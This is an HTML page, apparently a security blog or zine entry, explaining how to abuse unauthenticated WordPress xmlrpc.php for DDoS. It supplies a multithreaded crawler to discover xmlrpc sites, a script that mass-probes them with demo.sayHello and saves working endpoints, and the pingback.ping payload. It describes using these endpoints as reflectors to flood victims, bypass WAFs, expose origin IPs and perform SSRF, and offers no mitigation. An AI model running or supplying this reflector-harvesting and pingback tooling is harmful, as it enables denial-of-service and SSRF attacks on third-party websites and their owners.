@@ -1,0 +1,279 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'unsafe-inline'; script-src 'self' 'unsafe-inline'; img-src 'self' data:; base-uri 'none'; form-action 'none'">
+<meta name="referrer" content="no-referrer">
+<title>1.5 DDoS Using Unauthorized XMLRPC</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;background:#000;color:#c8c8c8;color-scheme:dark;font:15px/1.6 ui-monospace,"DejaVu Sans Mono",Menlo,Consolas,monospace}
+main{max-width:80ch;margin:0 auto;padding:28px 16px 48px}
+a{color:#e07272;text-decoration:none}
+a:hover,a:focus-visible{background:#e07272;color:#000;outline:none}
+nav{display:flex;justify-content:space-between;gap:12px;flex-wrap:wrap}
+hr{border:0;border-top:1px dashed #555;margin:22px 0}
+footer{color:#6d6d6d;text-align:center;font-size:13px}
+
+h1{font-size:20px;color:#fff;margin:0}
+h2{font-size:16px;color:#e07272;margin:28px 0 8px}
+.by{color:#6d6d6d;margin:4px 0 0}
+pre{background:#0e0e0e;border-left:3px solid #8b2e2e;padding:12px 14px;overflow-x:auto;font:13px/1.5 inherit;font-family:inherit}
+img{max-width:100%;height:auto}
+.pager{display:grid;grid-template-columns:1fr auto 1fr}
+.pager>:last-child{justify-self:end}
+.pager>:first-child{justify-self:start}
+
+.code-comment { color:#777; font-style:italic }
+.code-string { color:#9dc6a5 }
+.code-number { color:#d7ba7d }
+.code-keyword { color:#e07272; font-weight:bold }
+.code-type { color:#c8a0c8 }
+.code-function { color:#d6a76f }
+.code-command { color:#e07272; font-weight:bold }
+</style>
+<script src="../../codes.js" defer></script>
+</head>
+<body>
+<main>
+<h1>DDoS Using Unauthorized XMLRPC</h1>
+<hr>
+<article>
+<p>Muhammed Efe (interr) Erdoğan <a href="mailto:erdoganefe400@gmail.com">erdoganefe400@gmail.com</a></p>
+<p>xmlrpc is a protocol used for communication and data transferring between different systems. The most common example of xmlrpc is wordpress xmlrpc.php. It sounds like a amazing feature, but it has a catch. When it is left unauthorized, people can use its pingback method for DDoS attacks.</p>
+<p>To detect xmlrpc, I usually check the source code of website. If there is a line like:</p>
+<pre><code class="language-python">href="https://websiteurl.com/xmlrpc.php?rsd"
+</code></pre>
+<p>It means that they're using xmlrpc. Nowadays, modern systems use Rest API instead of xmlrpc. But, xmlrpc.php is still so popular, especially on WordPress websites. The problem is that most of them are left unauthorized. I wondered how many websites I could find that have xmlrpc enabled. So, I started researching.</p>
+<p>First, I needed a web crawler to find websites which use xmlrpc. So, I decided to code my own one. It was a really fun project to code.</p>
+<pre><code class="language-python">def getLinks(url, file):
+    global linkN, errorN
+ 
+    log(f"[getLinks] Crawling: {url}")
+    time.sleep(sleepTime)
+    source = ""
+    request = urllib.request.Request(url, headers={"User-Agent": "Mozilla/5.0"})
+
+    try:
+        with urllib.request.urlopen(request, timeout=10) as response:
+            contentType = response.headers.get("Content-Type", "").lower()
+            isHtml = "text/html" in contentType or "application/xhtml" in contentType
+ 
+            if not isHtml:
+                if crawlerMode != 2:
+                    return
+                if not any(t in contentType for t in readableTypes):
+                    return
+
+            source = response.read(maxReadSize).decode("utf-8", errors="ignore")
+    except Exception as e:
+        log(f"[ERROR] Request failed ({url}): {e}")
+        with stateLock:
+            with open(errorFile, "a", encoding="utf-8") as errors:
+                errors.write(f"[ERROR] {url}: {e} \n")
+            if statsMode:
+                errorN += 1
+        return
+    if crawlerMode == 2:
+        if keyWord.lower() in html.unescape(source).lower():
+            with stateLock:
+                writeFinalLinks(file, [url])
+ 
+    if not isHtml:
+        return
+
+    hrefLinks = re.findall(r'href=["\'](.*?)["\']', source, re.IGNORECASE)
+    httpsLinks = re.findall(r'https:\/\/[^\s"\'<>\\]+', source)
+    finalList = hrefLinks + httpsLinks
+
+    finalList = filterLinks(finalList, url)
+    finalList = list(dict.fromkeys(finalList))
+
+    with stateLock:
+        finalList = findDifferentLinks(finalList)
+        if crawlerMode == 1:
+            keyWordLinks = []
+            for link in finalList:
+                if keyWord.lower() in link.lower():
+                    keyWordLinks.append(link)
+ 
+            writeFinalLinks(file, keyWordLinks)
+ 
+        crawlList = []
+        for l in finalList:
+            if isCrawlable(l):
+                crawlList.append(l)
+
+        if crawlerMode == 0 or crawlerMode == 3:
+            writeFinalLinks(file, crawlList)
+ 
+        if statsMode:
+            linkN += len(finalList)
+ 
+    log(f"[getLinks] {len(finalList)} new links found in {url}")
+ 
+    for newUrl in crawlList:
+        registerUrl(newUrl)
+</code></pre>
+<p>getLinks function is the main function of code. First, it sends a request to save its response. I put some sleep time between every request to avoid getting banned. After that, it regexes links start with href and links start with https and filters already visited ones. And lastly, it calls registerUrl function for every new unique url.</p>
+<p>Before continuing, I should explain what "crawlerMode" variable is. This web crawler works in four modes.</p>
+<p>-> Default mode (0): This mode only searches for new links and visits them on order. This mode is used to find as many links as possible. 
+</p>
+<p>-> Url searching mode (1): This mode searches given keyword inside urls it found. This mode is used to find spesific urls which contain given keyword.</p>
+<p>-> Content searching mode (2): This mode searches given keyword inside website contents. This mode is used to find spesific websites which contain given keyword.</p>
+<p>-> Single-site mode (3): This mode crawls only given domain. This can be used for mapping spesific websites.</p>
+<p>Now, after finding new unique urls, it's time to visit them in order.
+</p>
+<pre><code class="language-python">def registerUrl(url):
+    global maxThreadN, maxThreadT
+ 
+    if stopEvent.is_set():
+        return
+ 
+    domain = urlparse(url).netloc.removeprefix("www.")
+    if not domain:
+        return
+    
+    if crawlerMode == 3: 
+        threadLimit = mode3ThreadN
+    else:
+        threadLimit = 1
+
+    with stateLock:
+        if domain not in domainQueues:
+            domainQueues[domain] = queue.Queue()
+            log(f"[registerUrl] Queue created: {domain}")
+        domainQueues[domain].put(url)
+ 
+        if activeDomains.get(domain, 0) < threadLimit:
+            activeDomains[domain] = activeDomains.get(domain, 0) + 1
+            log(f"[registerUrl] Starting new thread for domain: {domain}")
+            executor.submit(domainWorker, domain)
+ 
+            ...
+</code></pre>
+<p>registerUrl function puts all new urls to queues. But we can't just put all of them into one queue and visit them in order. So, code groups them by their domain. Every domain has its own queue and worker. For example; if the thread limit is 100, the code can crawl 100 different sites at the same time.</p>
+<pre><code class="language-python">def domainWorker(domain):
+    targetQueue = domainQueues[domain]
+    log(f"[domainWorker] Thread started: {domain}")
+ 
+    while not stopEvent.is_set():
+        try:
+            currentUrl = targetQueue.get(timeout=3)
+        except queue.Empty:
+            with stateLock: # Check again with stateLock
+                if targetQueue.empty():
+                    activeDomains[domain] -= 1
+                    if activeDomains[domain] == 0:
+                        del activeDomains[domain]
+                    log(f"[domainWorker] Queue empty, closing thread: {domain}")
+                    return
+            continue
+
+        try:
+            getLinks(currentUrl, file)
+        except Exception as e:
+            log(f"[ERROR] domainWorker error: {currentUrl}: {e}")
+        finally:
+            targetQueue.task_done()
+</code></pre>
+<p>domainWorker function checks that if domain's queue is empty, if not, selects the next link and calls getLinks function, the function responsible for sending requests, boring filtering things, regexing and returning new unique links. The code continues in this loop.</p>
+<p>You can see the full version of the code here: <a href="https://github.com/interr2/web-crawler" target="_blank">https://github.com/interr2/web-crawler</a>
+</p>
+<p>Now we have a crawler which can find websites which using xmlrpc. It's time to check these websites to see if they've been left unauthorized.</p>
+<pre><code>&lt;methodCall&gt;
+  &lt;methodName&gt;demo.sayHello&lt;/methodName&gt;
+  &lt;params&gt;&lt;/params&gt;
+&lt;/methodCall&gt;
+</code></pre>
+<p>sayHello method is an easy way to understand it. If the website returns "Hello!" to us, it means that xmlrpc is unauthorized.</p>
+<p>This process can be automated with a simple python code like this: <a href="https://github.com/interr2/xmlrpc-checker" target="_blank">https://github.com/interr2/xmlrpc-checker</a></p>
+<pre><code class="language-python">import urllib.request
+import argparse
+ 
+def xmlrpc(url, method, params, maxReadSize):
+    payload = f'&lt;?xml version="1.0"?&gt;&lt;methodCall&gt;&lt;methodName&gt;{method}&lt;/methodName&gt;{params}&lt;/methodCall&gt;'
+ 
+    request = urllib.request.Request(url, data=payload.encode("utf-8"), headers={
+            "Content-Type": "text/xml",
+            "User-Agent": "Mozilla/5.0",
+        }, method="POST")
+ 
+    try:
+        with urllib.request.urlopen(request, timeout=10) as req:
+            return req.status, req.read(maxReadSize).decode("utf-8")
+    except Exception as e:
+        print(e)
+        return None, ""
+
+def listUrls(fileName, list):
+    with open(fileName, "r", encoding="utf-8") as links:
+        for link in links:
+            link = link.strip()
+            if link:
+                list.append(link)
+ 
+def writeUrls(fileName, list):
+    count = 0
+    with open(fileName, "w", encoding="utf-8") as linkFile:
+        for link in list:
+            count += 1
+            linkFile.write(link + "\n")
+        print(f"{count} xmlrpc links are working!")
+        print(f"Working ones wrote at {fileName}")
+
+if __name__ == “__main__”:
+    # Boring argparse things.
+    parser = argparse.ArgumentParser(description="xmlrpc checker")
+    parser.add_argument("file", help="File to read links")
+    parser.add_argument("--xmlrpc-file", default="xmlrpc.txt", help="File to write working xmlrpc links")
+    args = parser.parse_args()
+
+    file = args.file
+    xmlrpcFile = args.xmlrpc_file
+    urls = []
+    yoink = set()
+    maxReadSize = 5 * 1024 * 1024
+
+    listUrls(file, urls)
+    for url in urls:
+        code, body = xmlrpc(url, "demo.sayHello", "&lt;params&gt;&lt;/params&gt;", maxReadSize)
+        print(f"[sayHello] {url}: HTTP {code}")
+        if "Hello!" in body:
+            print(f"[FOUND] xmlrpc works! {url}")
+            yoink.add(url)
+ 
+    writeUrls(xmlrpcFile, yoink)
+</code></pre>
+<p>This code reads potential xmlrpc links from .txt file, tests them and writes the working ones. Note that websites should start with https:// and should end with /xmlrpc.php.
+</p>
+<p>After finding xmlrpc links which we can use, it's time for actually using them. The method we're gonna use is the "pingback.ping" method. Normally, this method is used for sending notifications automatically when another website gives your link in their blogs. When the website takes that notification, it sends a request to validate pingback.ping request. This method can be used for DDoS or SSRF. It's used like this:
+</p>
+<pre><code>&lt;?xml version="1.0"?&gt;
+&lt;methodCall&gt;
+  &lt;methodName&gt;pingback.ping&lt;/methodName&gt;
+  &lt;params&gt;
+    &lt;param&gt;&lt;value&gt;&lt;string&gt;SOURCE_URL&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;
+    &lt;param&gt;&lt;value&gt;&lt;string&gt;TARGET_URL&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;
+  &lt;/params&gt;
+&lt;/methodCall&gt;
+</code></pre>
+<p>SOURCE_URL: Website that sends the pingback. SOURCE_URL is used as victim url or webhook.</p>
+<p>TARGET_URL: Website that receives and checks the pingback. TARGET_URL is used as unauthorized xmlrpc link.</p>
+<p>Attackers can change these parameters with any website, and an attacker with lots of unauthorized xmlrpc links can launch a DDoS attack on websites they want. Some websites use WAF to prevent these types of attacks. But attackers can also bypass WAF if xmlrpc is left unauthorized. If attackers give a webhook as SOURCE_URL, the server's ip can be revealed. And with that, attackers can directly launch a DDoS attack on the server. Also, attackers can use the same method for SSRF attacks.</p>
+<p>Thanks for reading!</p>
+</article>
+<hr>
+<nav class="pager"><a id="prev" href="../1.4/">&lt; 1.4</a><a href="../1/">[ index ]</a><a id="next" href="../1.6/">1.6 &gt;</a></nav>
+</main>
+<script>
+if(location.protocol==='file:')document.querySelectorAll('a[href]:not([href^="http"])').forEach(function(a){a.setAttribute('href',a.getAttribute('href').replace(/\/(#.*)?$/,'/index.html$1'))});
+document.addEventListener('keydown',function(e){
+if(e.altKey||e.ctrlKey||e.metaKey||e.shiftKey)return;
+var id=e.key==='ArrowLeft'?'prev':e.key==='ArrowRight'?'next':null,a=id&&document.getElementById(id);
+if(a)location.href=a.href;
+});
+</script>
+</body>
+</html>
